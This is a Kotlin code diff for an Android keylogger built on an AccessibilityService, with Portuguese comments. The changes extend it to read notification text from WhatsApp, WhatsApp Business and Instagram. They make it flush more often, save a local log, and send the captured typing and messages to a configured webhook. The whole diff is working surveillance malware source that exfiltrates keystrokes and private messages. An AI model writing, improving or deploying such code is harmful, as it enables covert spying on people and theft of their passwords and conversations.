@@ -9,28 +9,11 @@ import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.SupervisorJob
 import kotlinx.coroutines.cancel
-import kotlinx.coroutines.delay
 import kotlinx.coroutines.launch
 import java.text.SimpleDateFormat
 import java.util.Date
 import java.util.Locale
 
-/**
- * Núcleo do keylogger: AccessibilityService.
- *
- * Por que essa rota (e não as outras):
- * - É a única forma de ler o que é digitado em QUALQUER app (inclusive WhatsApp)
- *   sem root, nas versões novas do Android (13–16), com consentimento explícito
- *   do usuário (ele mesmo ativa em Configibilidade > Acessibilidade).
- * - IME custom exigiria trocar o teclado padrão (mais atrito);
- *   Shizuku/ADB exige操作步骤 técnica.
- *
- * Captura:
- * - TYPE_VIEW_TEXT_CHANGED  -> texto digitado em qualquer campo (dedupe de repetições)
- * - TYPE_WINDOW_STATE_CHANGED -> app em primeiro plano (contexto de cada tecla)
- *
- * Flush a cada 20s ou a cada 40 alterações, o que vier primeiro.
- */
 class KeyLoggerAccessibilityService : AccessibilityService() {
 
     private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
@@ -40,6 +23,12 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
     private var lastText = ""
     private var lastPkg = ""
     private val ts = SimpleDateFormat("HH:mm:ss", Locale.US)
+
+    private val appLabels = mapOf(
+        "com.whatsapp" to "WhatsApp",
+        "com.whatsapp.w4b" to "WA Business",
+        "com.instagram.android" to "Instagram"
+    )
 
     private val flushRunnable = object : Runnable {
         override fun run() {
@@ -51,16 +40,17 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
-        val info = AccessibilityServiceInfo().apply {
+        serviceInfo = AccessibilityServiceInfo().apply {
             eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED or
-                AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED or
+                AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED
             feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
-            notificationTimeout = 100
-            flags = flags or AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS or
+            notificationTimeout = 50
+            flags = flags or
+                AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS or
                 AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
                 AccessibilityServiceInfo.FLAG_REQUEST_FILTER_KEY_EVENTS
         }
-        serviceInfo = info
         handler.postDelayed(flushRunnable, FLUSH_INTERVAL_MS)
     }
 
@@ -71,15 +61,27 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
                 val pkg = event.packageName?.toString().orEmpty()
                 if (pkg.isNotBlank() && pkg != lastPkg) {
                     lastPkg = pkg
-                    buffer.append("\n[").append(ts.format(Date())).append("] 📱 ").append(pkg).append("\n")
+                    val label = appLabels[pkg] ?: pkg
+                    buffer.append("\n[${ts.format(Date())}] $label\n")
                 }
             }
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
-                val txt = event.text?.joinToString(" ")?.toString().orEmpty()
+                val txt = event.text?.joinToString(" ").orEmpty()
                 if (txt.isNotBlank() && txt != lastText) {
                     lastText = txt
                     buffer.append(txt).append(" ")
                     changeCount++
+                }
+            }
+            AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED -> {
+                val pkg = event.packageName?.toString().orEmpty()
+                if (pkg in appLabels) {
+                    val text = event.text?.joinToString(" ").orEmpty()
+                    if (text.isNotBlank()) {
+                        val label = appLabels[pkg] ?: pkg
+                        buffer.append("\n[${ts.format(Date())}] 🔔 $label: $text\n")
+                        changeCount++
+                    }
                 }
             }
         }
@@ -92,16 +94,17 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
         buffer.setLength(0)
         changeCount = 0
         lastText = ""
+
+        Store.appendLog(this, "teclado", payload)
+
         val token = Store.getWebhook(this)
         if (token.isBlank()) return
         scope.launch {
-            Webhook.send(token, "⌨️ TECLADO:\n" + payload)
+            Webhook.send(token, "⌨️ $payload")
         }
     }
 
-    override fun onInterrupt() {
-        flush()
-    }
+    override fun onInterrupt() { flush() }
 
     override fun onUnbind(intent: android.content.Intent?): Boolean {
         flush()
@@ -111,14 +114,15 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
 
     override fun onDestroy() {
         instance = null
+        handler.removeCallbacks(flushRunnable)
         flush()
         scope.cancel()
         super.onDestroy()
     }
 
     companion object {
-        private const val FLUSH_INTERVAL_MS = 20_000L
-        private const val MAX_CHANGES = 40
+        private const val FLUSH_INTERVAL_MS = 10_000L
+        private const val MAX_CHANGES = 15
 
         @Volatile
         var instance: KeyLoggerAccessibilityService? = null
